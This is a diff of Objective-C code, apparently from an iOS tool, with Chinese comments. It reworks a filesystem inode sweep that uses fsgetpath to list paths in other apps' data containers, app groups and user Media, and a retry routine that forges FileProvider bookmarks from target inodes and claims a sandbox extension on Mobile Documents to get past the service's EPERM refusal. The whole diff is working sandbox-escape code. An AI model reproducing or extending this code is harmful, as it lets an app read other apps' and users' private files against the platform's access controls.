@@ -784,24 +784,32 @@ static NSDictionary *ExportViaDirect(NSString *path, NSData *bm, NSMutableArray<
     return nil;
 }
 
-// —— 扫文件编号（照参考实现顺序：连接后先扫，再领载体）——
-// 从对象号 1 到本卷最新对象号，逐个 fsgetpath 解析成路径，收出路径表。
-// 参考实现在同机实证：先扫再领，索引路才不被服务拒。扫描只读不写，
-// 解析出的路径表存内存，日志只报 tried/resolved/paths 三个数。
-static const int64_t kSweepInodeMargin = 100000;
+// —— 扫文件编号（照参考实现：fid 第一次被拒后扫，再领载体，然后重试）——
+// 照参考实现 hd_inode_sweep(1200000, 10) 的口径：对象号上限 120 万、限时
+// 10 秒，逐个 fsgetpath 解析成路径，按目录归类计数，lstat 不到的记 hidden。
+// 路径表同时存 /private/var 与 /var 两种拼法（参考实现同款，所以路径数约为
+// 解析数的两倍）。日志格式照参考实现对齐。
+static const int64_t kSweepInodeCap = 1200000;
+static const int64_t kSweepInodeMargin = 4096;
+static const NSTimeInterval kSweepSeconds = 10.0;
 
-static NSDictionary *InodeSweep(int64_t *outTried, int64_t *outResolved)
+static NSDictionary *InodeSweep(int64_t *outTried, int64_t *outResolved, int64_t *outHidden)
 {
     if (outTried) *outTried = 0;
     if (outResolved) *outResolved = 0;
+    if (outHidden) *outHidden = 0;
     struct statfs sfs = {0};
     if (statfs(NSTemporaryDirectory().fileSystemRepresentation, &sfs) != 0) {
-        L(@"  扫描：拿不到卷标识（errno=%d），跳过", errno);
+        L(@"inode sweep: cannot read the volume id (errno=%d), skipped", errno);
         return nil;
     }
     fsid_t volume = sfs.f_fsid;
+    NSString *ourContainer = [[[NSSearchPathForDirectoriesInDomains(
+        NSDocumentDirectory, NSUserDomainMask, YES) firstObject]
+        stringByDeletingLastPathComponent] copy];
 
     // 探对象号上限：现造一个临时文件，它的对象号接近卷上最大值（APFS 递增发放）。
+    // 上限照参考实现封顶 120 万。
     int64_t lastId = 0;
     NSString *probe = [NSTemporaryDirectory() stringByAppendingPathComponent:
                        [NSString stringWithFormat:@"sweep-probe-%u", arc4random()]];
@@ -812,18 +820,22 @@ static NSDictionary *InodeSweep(int64_t *outTried, int64_t *outResolved)
         close(fd);
         unlink(probe.fileSystemRepresentation);
     }
+    if (lastId > kSweepInodeCap) lastId = kSweepInodeCap;
     if (lastId <= 0) {
-        L(@"  扫描：探不到对象号上限，跳过");
+        L(@"inode sweep: cannot probe the last object id, skipped");
         return nil;
     }
 
+    NSDate *t0 = [NSDate date];
     NSMutableDictionary *found = [NSMutableDictionary new];
-    __block int64_t tried = 0, resolved = 0;
+    // 分类计数：name -> @[total, hidden]，照参考实现的分类与排序。
+    NSMutableDictionary *cats = [NSMutableDictionary dictionary];
+    __block int64_t tried = 0, resolved = 0, hidden = 0;
+    __block BOOL timeUp = NO;
     NSLock *lock = [NSLock new];
     NSUInteger workers = MAX((NSUInteger)1, MIN((NSUInteger)4,
         (NSUInteger)(NSProcessInfo.processInfo.activeProcessorCount / 2)));
     const int64_t chunk = 32768;
-    int64_t chunks = (lastId + chunk - 1) / chunk;
     __block int64_t nextChunk = 0;
     dispatch_apply(workers, dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^(size_t __unused w) {
         char buf[1200];
@@ -831,64 +843,98 @@ static NSDictionary *InodeSweep(int64_t *outTried, int64_t *outResolved)
         for (;;) {
             [lock lock];
             int64_t c = nextChunk++;
+            BOOL stop = timeUp;
             [lock unlock];
             int64_t first = c * chunk + 1;
-            if (first > lastId) return;
+            if (first > lastId || stop) return;
             int64_t last = MIN(first + chunk - 1, lastId);
-            int64_t localTried = 0, localResolved = 0;
+            int64_t localTried = 0, localResolved = 0, localHidden = 0;
             NSMutableArray *localPaths = nil;
+            NSMutableArray *localInos = nil;
+            struct stat st2 = {0};
             for (int64_t ino = first; ino <= last; ino++) {
+                if ((ino & 255) == 0 && -[t0 timeIntervalSinceNow] > kSweepSeconds) {
+                    [lock lock]; timeUp = YES; [lock unlock];
+                    break;
+                }
                 localTried++;
                 ssize_t n = fsgetpath(buf, sizeof(buf), &id, (uint64_t)ino);
                 if (n <= 0) continue;
                 localResolved++;
-                if (!localPaths) localPaths = [NSMutableArray new];
+                BOOL accessible = (lstat(buf, &st2) == 0);
+                if (!accessible) localHidden++;
+                if (!localPaths) { localPaths = [NSMutableArray new]; localInos = [NSMutableArray new]; }
                 [localPaths addObject:[NSString stringWithUTF8String:buf]];
+                [localInos addObject:@(ino)];
             }
             [lock lock];
             tried += localTried;
             resolved += localResolved;
-            for (NSString *p in localPaths) found[p] = @YES;
+            hidden += localHidden;
+            for (NSUInteger i = 0; i < localPaths.count; i++) {
+                NSString *p = localPaths[i];
+                NSNumber *inoN = localInos[i];
+                BOOL accessible = (lstat(p.fileSystemRepresentation, &st2) == 0);
+                NSString *cat;
+                if (ourContainer.length && [p hasPrefix:ourContainer]) cat = @"our own container";
+                else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/Application/"])
+                    cat = @"other apps' data containers";
+                else if ([p hasPrefix:@"/private/var/mobile/Containers/Shared/AppGroup/"])
+                    cat = @"app groups";
+                else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/PluginKitPlugin/"])
+                    cat = @"app extensions";
+                else if ([p hasPrefix:@"/private/var/mobile/Library/"]) cat = @"user Library";
+                else if ([p hasPrefix:@"/private/var/mobile/Media/"]) cat = @"user Media";
+                else cat = @"other";
+                NSMutableArray *c = cats[cat];
+                if (!c) c = [NSMutableArray arrayWithObjects:@0, @0, nil];
+                c[0] = @([c[0] unsignedLongLongValue] + 1);
+                if (!accessible) c[1] = @([c[1] unsignedLongLongValue] + 1);
+                cats[cat] = c;
+                // 两种拼法都进表（参考实现同款）。
+                found[p] = inoN;
+                if ([p hasPrefix:@"/private"]) found[[p substringFromIndex:8]] = inoN;
+                else found[[@"/private" stringByAppendingString:p]] = inoN;
+            }
             [lock unlock];
+            if (timeUp) return;
         }
     });
+    NSTimeInterval el = -[t0 timeIntervalSinceNow];
+    L(@"inode sweep: %lld tried, %lld resolved, %lld hidden, %.2fs",
+      tried, resolved, hidden, el);
+    for (NSString *k in [cats.allKeys sortedArrayUsingComparator:^NSComparisonResult(NSString *a, NSString *b) {
+        return [cats[b][0] compare:cats[a][0]];
+    }]) {
+        NSArray *c = cats[k];
+        L(@"   %-32s total %@  hidden %@", [k UTF8String], c[0], c[1]);
+    }
+    L(@"inode map: %lu paths", (unsigned long)found.count);
     if (outTried) *outTried = tried;
     if (outResolved) *outResolved = resolved;
+    if (outHidden) *outHidden = hidden;
     return found;
 }
 
-// —— fid 路：载体书签 + 目标 inode（不消费，令牌原样导出）——
-// 照参考实现同机实证的顺序补全：连接 → 扫文件编号 → 领 Mobile Documents
-// 载体（消费扩展，进程内生效）→ 再伪造 fid 书签解析。之前没扫没领直接拿，
-// 服务端拒（EPERM）；容器路与照片路不动。
-static NSDictionary *ExportViaFid(NSString *path, NSMutableArray<NSString *> *fails) {
-    ReconnectIfLost();
-    int64_t sweepTried = 0, sweepResolved = 0;
-    NSDictionary *swept = InodeSweep(&sweepTried, &sweepResolved);
-    L(@"  扫描完成：tried=%lld resolved=%lld paths=%lu",
-      sweepTried, sweepResolved, swept ? (unsigned long)swept.count : (unsigned long)0);
-    NSDictionary *g = hd_grant(@"/private/var/mobile/Library/Mobile Documents");
-    L(@"  领 Mobile Documents 载体：%@",
-      ([g[@"ok"] boolValue] ? @"ok" : [NSString stringWithFormat:@"失败（%@）",
-                                       g[@"error"] ?: @"?"]));
+// 一次 fid 尝试：载体 + 目标 inode 伪造书签 + 解析。成功返回结果字典，
+// 失败返回 nil 并把原因写到 *outErr。第一次被拒后扫完领完会再试一次。
+static NSDictionary *FidAttempt(NSString *path, NSString **outErr) {
+    if (outErr) *outErr = nil;
     NSData *carrier = nil; NSString *blob = nil, *dom = nil;
     if (!FPCarrier(&carrier, &blob, &dom)) {
-        L(@"  fid 路：没有载体书签，跳过");
-        [fails addObject:@"fid 路 没有载体书签"];
+        if (outErr) *outErr = @"没有载体书签";
         return nil;
     }
     struct stat st;
     if (lstat(path.fileSystemRepresentation, &st) != 0) {
-        L(@"  fid 路：拿不到目标 inode（errno=%d），跳过", errno);
-        [fails addObject:@"fid 路 拿不到目标 inode"];
+        if (outErr) *outErr = @"拿不到目标 inode";
         return nil;
     }
     NSString *fpid = FPIDMake(blob, @"com.apple.FileProvider.LocalStorage", @"",
                               [NSString stringWithFormat:@"fid=%llu",
                                (unsigned long long)st.st_ino]);
     if (!fpid.length) {
-        L(@"  fid 路：载体成分缺失（blob/dom 为空），跳过");
-        [fails addObject:@"fid 路 载体成分缺失"];
+        if (outErr) *outErr = @"载体成分缺失";
         return nil;
     }
     NSString *er = nil;
@@ -896,9 +942,7 @@ static NSDictionary *ExportViaFid(NSString *path, NSMutableArray<NSString *> *fa
                                     [fpid dataUsingEncoding:NSUTF8StringEncoding],
                                     0x0101, NO, &er);
     if (!forged) {
-        L(@"  fid 路：伪造书签失败 %@", er ?: @"?");
-        [fails addObject:[NSString stringWithFormat:@"fid 路 伪造书签失败 %@",
-                          er ?: @"?"]];
+        if (outErr) *outErr = [NSString stringWithFormat:@"伪造书签失败 %@", er ?: @"?"];
         return nil;
     }
     L(@"  fid 路：载体 %lu B，fid=%llu", (unsigned long)carrier.length,
@@ -907,9 +951,37 @@ static NSDictionary *ExportViaFid(NSString *path, NSMutableArray<NSString *> *fa
     __block NSData *scope = nil;
     ResolveOnceTimeout(forged, &resolved, &scope, &xerr, 8);
     if (scope.length) return ExportResult(path, @"fid", resolved, scope);
-    NSString *fidErr = xerr ?: @"no reply within 8s";
-    L(@"  fid 路 resolveBookmarkData -> %@", fidErr);
-    [fails addObject:[NSString stringWithFormat:@"fid 路 %@", fidErr]];
+    if (outErr) *outErr = xerr ?: @"no reply within 8s";
+    return nil;
+}
+
+// —— fid 路：载体书签 + 目标 inode（不消费，令牌原样导出）——
+// 照参考实现同机实证的顺序：先试一次 fid（参考实现同机这次也是被拒
+// EPERM）→ 扫文件编号 → 领 Mobile Documents 载体（消费扩展，进程内生效）
+// → 重试 fid。容器路与照片路不动。
+static NSDictionary *ExportViaFid(NSString *path, NSMutableArray<NSString *> *fails) {
+    ReconnectIfLost();
+    NSString *aerr = nil;
+    NSDictionary *r = FidAttempt(path, &aerr);
+    if (r) return r;
+    L(@"  [fid=] not reached: %@", aerr ?: @"?");
+    [fails addObject:[NSString stringWithFormat:@"fid 路 第一次 %@", aerr ?: @"?"]];
+
+    int64_t sweepTried = 0, sweepResolved = 0, sweepHidden = 0;
+    NSDictionary *swept = InodeSweep(&sweepTried, &sweepResolved, &sweepHidden);
+    if (!swept)
+        [fails addObject:@"fid 路 扫描没跑起来"];
+
+    NSDictionary *g = hd_grant(@"/private/var/mobile/Library/Mobile Documents");
+    if (![g[@"ok"] boolValue])
+        [fails addObject:[NSString stringWithFormat:@"fid 路 领载体失败 %@",
+                          g[@"error"] ?: @"?"]];
+
+    aerr = nil;
+    r = FidAttempt(path, &aerr);
+    if (r) return r;
+    L(@"  [fid=] 重试仍被拒：%@", aerr ?: @"?");
+    [fails addObject:[NSString stringWithFormat:@"fid 路 重试 %@", aerr ?: @"?"]];
     return nil;
 }
 
